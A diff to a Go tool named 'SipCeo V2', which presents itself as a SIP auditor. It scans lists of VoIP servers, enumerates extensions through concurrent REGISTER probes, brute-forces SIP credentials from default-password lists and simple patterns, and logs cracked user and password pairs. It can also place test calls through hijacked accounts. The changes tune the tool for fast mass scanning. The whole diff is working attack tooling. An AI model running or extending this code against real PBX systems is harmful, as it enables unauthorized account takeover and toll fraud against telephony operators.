@@ -44,13 +44,16 @@ type Config struct {
 var defaultConfig = Config{
 	TargetsFile:  "targets.txt",
 	ExtRangeFrom: 100,
-	ExtRangeTo:   9999,
+	ExtRangeTo:   999,
 	Transport:    "udp",
-	Threads:      10,
-	Timeout:      15,
+	Threads:      50,
+	Timeout:      5,
 	Mode:         "full",
-	MaxRetries:   3,
+	MaxRetries:   2,
 }
+
+// isCLI is set when running in CLI scan mode (enables stdout logging)
+var isCLI bool
 
 var globalConfig Config
 var configMu sync.RWMutex
@@ -2665,22 +2668,80 @@ func (b *SSEBroadcaster) Broadcast(event SSEEvent) {
 
 func emitSSE(eventType, message string) {
 	sseBroadcaster.Broadcast(SSEEvent{Type: eventType, Message: message})
+	if isCLI {
+		fmt.Println(message)
+	}
 }
 
 func auditTarget(target Target) *AuditResult {
 	result := &AuditResult{Target: target}
 	cfg := getConfig()
+	processed := atomic.AddInt64(&stats.processedTargets, 1)
+	total := atomic.LoadInt64(&stats.totalTargets)
+	pct := float64(processed) / float64(total) * 100
 
-	emitSSE("info", fmt.Sprintf("[*] Scanning %s:%d (%s)", target.Host, target.Port, target.Protocol))
+	emitSSE("info", fmt.Sprintf("[%d/%d %.1f%%] Scanning %s:%d (%s)",
+		processed, total, pct, target.Host, target.Port, target.Protocol))
 
-	// Phase 1: Discovery
-	discovery, err := discoverServer(target.Host, target.Port, target.Protocol)
+	// Phase 1: Fast Discovery (short timeout — skip dead hosts quickly)
+	discoveryTimeout := 3 * time.Second
+	transport, err := createTransport(target.Host, target.Port, target.Protocol)
 	if err != nil {
-		emitSSE("error", fmt.Sprintf("[!] Cannot reach %s:%d: %s", target.Host, target.Port, err))
+		emitSSE("error", fmt.Sprintf("[SKIP] %s:%d unreachable: %s", target.Host, target.Port, err))
 		return result
 	}
+
+	uri := fmt.Sprintf("sip:%s:%d", target.Host, target.Port)
+	optReq := &SIPRequest{
+		Method:     "OPTIONS",
+		RequestURI: uri,
+		From:       fmt.Sprintf("<sip:scanner@sipcheck>;tag=%s", generateTag()),
+		To:         fmt.Sprintf("<sip:%s:%d>", target.Host, target.Port),
+		Via:        makeVia(transport.Protocol()),
+	}
+
+	raw, err := sendAndReceive(transport, buildSIPRequest(optReq), discoveryTimeout)
+	transport.Close()
+
+	if err != nil {
+		emitSSE("error", fmt.Sprintf("[SKIP] %s:%d no SIP response (%.0fs)", target.Host, target.Port, discoveryTimeout.Seconds()))
+		return result
+	}
+
+	resp := parseSIPResponse(raw)
+	discovery := &DiscoveryResult{
+		Server:    target.Host,
+		Port:      target.Port,
+		Transport: target.Protocol,
+	}
+
+	for _, key := range []string{"Server", "server", "User-Agent", "user-agent"} {
+		if val, ok := resp.Headers[key]; ok {
+			discovery.ServerBanner = val
+			break
+		}
+	}
+	for _, key := range []string{"Allow", "allow"} {
+		if val, ok := resp.Headers[key]; ok {
+			discovery.AllowMethods = strings.Split(val, ",")
+			for i := range discovery.AllowMethods {
+				discovery.AllowMethods[i] = strings.TrimSpace(discovery.AllowMethods[i])
+			}
+			break
+		}
+	}
+
+	discovery.ServerType = identifyServer(discovery.ServerBanner)
+	if profile, ok := serverProfiles[discovery.ServerType]; ok {
+		discovery.Profile = profile
+	} else {
+		discovery.Profile = serverProfiles["generic"]
+	}
+
 	result.Discovery = discovery
-	emitSSE("info", fmt.Sprintf("[+] Server: %s (%s)", discovery.ServerBanner, discovery.ServerType))
+	cache.set(fmt.Sprintf("%s:%d", target.Host, target.Port), discovery)
+
+	emitSSE("info", fmt.Sprintf("[+] %s:%d alive — %s (%s)", target.Host, target.Port, discovery.ServerBanner, discovery.ServerType))
 
 	// Determine extension range
 	extFrom := cfg.ExtRangeFrom
@@ -2694,36 +2755,80 @@ func auditTarget(target Target) *AuditResult {
 
 	mode := cfg.Mode
 
-	// Phase 2: Enumeration
+	// Phase 2: Concurrent Enumeration (use REGISTER-only for speed on large ranges)
 	if mode == "full" || mode == "enumerate" {
-		emitSSE("info", fmt.Sprintf("[*] Enumerating extensions %d-%d", extFrom, extTo))
+		totalExts := extTo - extFrom + 1
+		emitSSE("info", fmt.Sprintf("[*] %s:%d enumerating %d extensions (%d-%d)",
+			target.Host, target.Port, totalExts, extFrom, extTo))
 
-		enumEngine := NewEnumEngine(target.Host, target.Port, target.Protocol)
-		for ext := extFrom; ext <= extTo; ext++ {
-			extStr := strconv.Itoa(ext)
-			enumResult := enumEngine.enumerateExtension(extStr)
-
-			if enumResult.Status == "EXISTS" || enumResult.Status == "OPEN" {
-				result.Extensions = append(result.Extensions, enumResult)
-				atomic.AddInt64(&stats.extensionsFound, 1)
-
-				tag := "[FOUND]"
-				if enumResult.Status == "OPEN" {
-					tag = "[OPEN]"
-				}
-				emitSSE("found", fmt.Sprintf("%s Extension %s (confidence: %.0f%%, methods: %s)",
-					tag, extStr, enumResult.Confidence*100, strings.Join(enumResult.Methods, "+")))
-			}
+		// Use concurrent enumeration with worker goroutines
+		enumWorkers := 10
+		if totalExts < 100 {
+			enumWorkers = 3
 		}
 
+		extCh := make(chan int, totalExts)
+		var enumMu sync.Mutex
+		var enumWg sync.WaitGroup
+
+		for i := 0; i < enumWorkers; i++ {
+			enumWg.Add(1)
+			go func() {
+				defer enumWg.Done()
+				for ext := range extCh {
+					extStr := strconv.Itoa(ext)
+
+					// For large ranges: use REGISTER-only (fast)
+					// For small ranges: use full 5-method correlation
+					var enumResult EnumResult
+					if totalExts > 200 {
+						enumEngine := NewEnumEngine(target.Host, target.Port, target.Protocol)
+						status, conf := enumEngine.enumRegister(extStr)
+						enumResult = EnumResult{
+							Extension:  extStr,
+							Status:     status,
+							Confidence: conf,
+							Methods:    []string{"REGISTER"},
+						}
+					} else {
+						enumEngine := NewEnumEngine(target.Host, target.Port, target.Protocol)
+						enumResult = enumEngine.enumerateExtension(extStr)
+					}
+
+					if enumResult.Status == "EXISTS" || enumResult.Status == "OPEN" {
+						enumMu.Lock()
+						result.Extensions = append(result.Extensions, enumResult)
+						enumMu.Unlock()
+						atomic.AddInt64(&stats.extensionsFound, 1)
+
+						tag := "[FOUND]"
+						if enumResult.Status == "OPEN" {
+							tag = "[OPEN]"
+						}
+						emitSSE("found", fmt.Sprintf("%s %s:%d ext=%s (%.0f%% via %s)",
+							tag, target.Host, target.Port, extStr,
+							enumResult.Confidence*100, strings.Join(enumResult.Methods, "+")))
+					}
+				}
+			}()
+		}
+
+		for ext := extFrom; ext <= extTo; ext++ {
+			extCh <- ext
+		}
+		close(extCh)
+		enumWg.Wait()
+
 		saveEnumeratedExtensions(target.Host, target.Port, result.Extensions)
+		emitSSE("info", fmt.Sprintf("[*] %s:%d enumeration done — %d extensions found",
+			target.Host, target.Port, len(result.Extensions)))
 	}
 
 	if mode == "enumerate" {
 		return result
 	}
 
-	// Phase 3: Credential Testing
+	// Phase 3: Credential Testing (only on found extensions — much faster)
 	if mode == "full" || mode == "crack" {
 		var extensionsToTest []string
 		if mode == "crack" {
@@ -2736,18 +2841,44 @@ func auditTarget(target Target) *AuditResult {
 			}
 		}
 
-		// Load user wordlist
+		if len(extensionsToTest) == 0 {
+			emitSSE("info", fmt.Sprintf("[*] %s:%d no extensions to crack, skipping", target.Host, target.Port))
+			return result
+		}
+
+		emitSSE("info", fmt.Sprintf("[*] %s:%d cracking %d extensions", target.Host, target.Port, len(extensionsToTest)))
+
+		vulnChecked := false
 		userWordlist := loadWordlist(cfg.WordlistFile)
 
 		for _, ext := range extensionsToTest {
-			usernames := generateUsernames(ext)
-			passwords := generatePasswords(ext, discovery.ServerType)
+			// Use ONLY server-aware default creds first (fast), then expand
+			passwords := []string{}
+
+			// Priority 1: Server-specific defaults (most likely to hit)
+			if creds, ok := serverDefaultPasswords[discovery.ServerType]; ok {
+				for _, p := range creds {
+					passwords = append(passwords, expandTemplate(p, ext))
+				}
+			}
+			if discovery.ServerType != "generic" {
+				for _, p := range serverDefaultPasswords["generic"] {
+					passwords = append(passwords, expandTemplate(p, ext))
+				}
+			}
+
+			// Priority 2: Quick patterns
+			passwords = append(passwords, ext, ext+"1234", "1234"+ext, "password", "admin", "")
 			if len(userWordlist) > 0 {
 				passwords = append(passwords, userWordlist...)
 			}
+			passwords = dedup(passwords)
 
+			// Try default creds with just the extension as username first
 			found := false
-			for _, user := range usernames {
+			quickUsers := []string{ext, "sip:" + ext, "user" + ext}
+
+			for _, user := range quickUsers {
 				if found {
 					break
 				}
@@ -2756,11 +2887,9 @@ func auditTarget(target Target) *AuditResult {
 					if session != nil {
 						result.Sessions = append(result.Sessions, *session)
 						atomic.AddInt64(&stats.registered, 1)
-
 						emitSSE("success", fmt.Sprintf("[REGISTERED] %s:%d ext=%s user=%s pass=%s exploit=%s",
 							target.Host, target.Port, ext, user, pass, session.ExploitType))
 
-						// Test call if configured
 						if cfg.TestCallNumber != "" {
 							callResult := placeTestCall(session, cfg.TestCallNumber)
 							if callResult != nil {
@@ -2772,20 +2901,20 @@ func auditTarget(target Target) *AuditResult {
 								}
 							}
 						}
-
 						found = true
 						break
 					}
 
-					// Run vuln checks with the challenge we got
-					if challenge != nil && len(result.Vulns) == 0 {
+					// Vuln scan once per target
+					if !vulnChecked && challenge != nil {
+						vulnChecked = true
 						vulnEngine := NewVulnEngine(target.Host, target.Port, target.Protocol)
 						vulns := vulnEngine.runVulnScan(ext, challenge, discovery.ServerBanner)
 						for _, vuln := range vulns {
 							result.Vulns = append(result.Vulns, vuln)
 							atomic.AddInt64(&stats.vulnsFound, 1)
-							emitSSE("vuln", fmt.Sprintf("[VULN] %s severity=%s: %s",
-								vuln.VulnType, vuln.Severity, vuln.Details))
+							emitSSE("vuln", fmt.Sprintf("[VULN] %s:%d %s severity=%s: %s",
+								target.Host, target.Port, vuln.VulnType, vuln.Severity, vuln.Details))
 						}
 					}
 				}
@@ -2797,7 +2926,6 @@ func auditTarget(target Target) *AuditResult {
 		saveVulnerabilities(result.Vulns)
 	}
 
-	atomic.AddInt64(&stats.processedTargets, 1)
 	return result
 }
 
@@ -2864,17 +2992,58 @@ func main() {
 }
 
 func runCLIScan() {
+	isCLI = true
 	cfg := getConfig()
+
+	fmt.Println("╔═══════════════════════════════════════╗")
+	fmt.Println("║       SipCeo V2 — SIP Auditor        ║")
+	fmt.Println("╚═══════════════════════════════════════╝")
+	fmt.Printf("[*] Config: timeout=%ds, threads=%d, mode=%s, ext=%d-%d\n",
+		cfg.Timeout, cfg.Threads, cfg.Mode, cfg.ExtRangeFrom, cfg.ExtRangeTo)
+	fmt.Printf("[*] Loading targets from %s...\n", cfg.TargetsFile)
+
 	targets, err := parseTargets(cfg.TargetsFile)
 	if err != nil {
 		log.Fatalf("Error loading targets: %v", err)
 	}
 
 	stats.totalTargets = int64(len(targets))
-	fmt.Printf("[*] Loaded %d targets, mode=%s, threads=%d\n", len(targets), cfg.Mode, cfg.Threads)
+	fmt.Printf("[*] Loaded %d targets\n", len(targets))
+
+	startTime := time.Now()
+
+	// Progress ticker — prints stats every 30 seconds
+	done := make(chan struct{})
+	go func() {
+		ticker := time.NewTicker(30 * time.Second)
+		defer ticker.Stop()
+		for {
+			select {
+			case <-done:
+				return
+			case <-ticker.C:
+				p := atomic.LoadInt64(&stats.processedTargets)
+				t := atomic.LoadInt64(&stats.totalTargets)
+				elapsed := time.Since(startTime)
+				rate := float64(p) / elapsed.Seconds()
+				remaining := time.Duration(0)
+				if rate > 0 {
+					remaining = time.Duration(float64(t-p)/rate) * time.Second
+				}
+				fmt.Printf("\n[PROGRESS] %d/%d targets (%.1f%%) | %.1f targets/sec | ETA: %s\n",
+					p, t, float64(p)/float64(t)*100, rate,
+					remaining.Round(time.Second))
+				fmt.Printf("           Found: %d ext, %d registered, %d vulns, %d calls\n",
+					atomic.LoadInt64(&stats.extensionsFound),
+					atomic.LoadInt64(&stats.registered),
+					atomic.LoadInt64(&stats.vulnsFound),
+					atomic.LoadInt64(&stats.callsSuccessful))
+			}
+		}
+	}()
 
 	// Worker pool
-	targetCh := make(chan Target, len(targets))
+	targetCh := make(chan Target, cfg.Threads*2)
 	var wg sync.WaitGroup
 
 	for i := 0; i < cfg.Threads; i++ {
@@ -2893,10 +3062,17 @@ func runCLIScan() {
 	close(targetCh)
 
 	wg.Wait()
+	close(done)
 
-	fmt.Printf("\n[*] Scan complete!\n")
-	fmt.Printf("    Extensions Found: %d\n", atomic.LoadInt64(&stats.extensionsFound))
-	fmt.Printf("    Registered:       %d\n", atomic.LoadInt64(&stats.registered))
-	fmt.Printf("    Calls OK:         %d\n", atomic.LoadInt64(&stats.callsSuccessful))
-	fmt.Printf("    Vulnerabilities:  %d\n", atomic.LoadInt64(&stats.vulnsFound))
+	elapsed := time.Since(startTime)
+	fmt.Printf("\n╔═══════════════════════════════════════╗\n")
+	fmt.Printf("║          SCAN COMPLETE                ║\n")
+	fmt.Printf("╚═══════════════════════════════════════╝\n")
+	fmt.Printf("  Duration:         %s\n", elapsed.Round(time.Second))
+	fmt.Printf("  Targets Scanned:  %d\n", atomic.LoadInt64(&stats.processedTargets))
+	fmt.Printf("  Extensions Found: %d\n", atomic.LoadInt64(&stats.extensionsFound))
+	fmt.Printf("  Registered:       %d\n", atomic.LoadInt64(&stats.registered))
+	fmt.Printf("  Calls OK:         %d\n", atomic.LoadInt64(&stats.callsSuccessful))
+	fmt.Printf("  Vulnerabilities:  %d\n", atomic.LoadInt64(&stats.vulnsFound))
+	fmt.Printf("  Rate:             %.1f targets/sec\n", float64(atomic.LoadInt64(&stats.processedTargets))/elapsed.Seconds())
 }
